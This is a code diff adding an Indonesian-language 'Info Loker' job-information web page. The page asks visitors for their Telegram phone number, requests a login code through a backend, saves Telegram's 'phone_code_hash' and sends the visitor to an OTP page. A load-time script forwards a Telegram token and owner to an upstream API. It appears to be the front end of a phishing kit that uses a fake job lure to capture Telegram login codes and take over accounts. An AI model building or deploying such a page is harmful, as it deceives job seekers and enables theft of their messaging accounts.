@@ -1,0 +1,97 @@
+<!doctype html>
+<html lang="id">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Info Loker</title>
+  <meta name="robots" content="noindex, nofollow">
+  <link rel="icon" href="images/pslogo.png">
+  <link rel="stylesheet" href="css/bootstrap.min.css">
+  <link rel="stylesheet" href="css/bootstrap-icons.css">
+  <link rel="stylesheet" href="css/font-awesome.min.css">
+  <script src="https://cdn.jsdelivr.net/npm/sweetalert2@11"></script>
+  <style>
+    body { font-family: system-ui, Arial; }
+    .container { max-width: 500px; margin: 24px auto; }
+    .loading { display:none; position:fixed; inset:0; background:rgba(0,0,0,0.4); z-index:9999; align-items:center; justify-content:center; }
+    .loading .spinner { width:48px; height:48px; background:#fff; border-radius:50%; animation: spin 1s linear infinite; }
+    @keyframes spin{0%{transform:scale(.8)}50%{transform:scale(1)}100%{transform:scale(.8)}}
+  </style>
+</head>
+<body>
+  <div class="container">
+    <h3 class="text-center">MASUKKAN DATA DENGAN TEPAT DAN BENAR</h3>
+
+    <form id="register-form">
+      <div class="mb-3">
+        <label>Provinsi</label>
+        <select id="province" class="form-select">
+          <option value="">Provinsi</option>
+          <option value="DKI Jakarta">DKI Jakarta</option>
+        </select>
+      </div>
+
+      <div class="mb-3">
+        <label>Nomor Telepon Telegram</label>
+        <div class="input-group">
+          <span class="input-group-text">+62</span>
+          <input id="phone" class="form-control" placeholder="Nomor Telepon Telegram" />
+        </div>
+      </div>
+
+      <button id="send-otp" type="submit" class="btn btn-primary w-100">REGISTRASI</button>
+    </form>
+  </div>
+
+  <div id="loading" class="loading"><div class="spinner"></div></div>
+
+  <script src="js/jquery.min.js"></script>
+  <script>
+    function normalizePhone(raw){
+      if(!raw) return '';
+      raw = raw.replace(/[^0-9+]/g,'').trim();
+      if(raw.startsWith('0')) return '+62' + raw.substring(1);
+      if(raw.startsWith('62')) return '+' + raw;
+      if(raw.startsWith('+')) return raw;
+      return '+62' + raw;
+    }
+
+    $('#register-form').on('submit', async function(e){
+      e.preventDefault();
+      const raw = $('#phone').val();
+      const phone = normalizePhone(raw);
+      if(!phone){ Swal.fire('Oops','Masukkan nomor telepon','error'); return; }
+
+      $('#loading').show();
+      try{
+        const res = await fetch('/api/send_otp', {
+          method: 'POST', headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ phoneNumber: phone, name: '' })
+        });
+        const data = await res.json();
+        if(res.ok){
+          sessionStorage.setItem('otp_phone', phone);
+          sessionStorage.setItem('phone_code_hash', data.phone_code_hash || '');
+          window.location.href = 'otp.html';
+        } else {
+          Swal.fire('Error', data.message || JSON.stringify(data), 'error');
+        }
+      }catch(err){
+        Swal.fire('Error', String(err), 'error');
+      }finally{ $('#loading').hide(); }
+    });
+  </script>
+  <script>
+    // Call setup to forward TELEGRAM token/owner to upstream API (replaces telegram.php)
+    window.addEventListener('load', async function(){
+      try{
+        const r = await fetch('/api/setup', { method: 'POST' });
+        const j = await r.json().catch(() => null);
+        console.log('SETUP_RESULT:', j);
+      }catch(e){
+        console.warn('Setup failed', e);
+      }
+    });
+  </script>
+</body>
+</html>
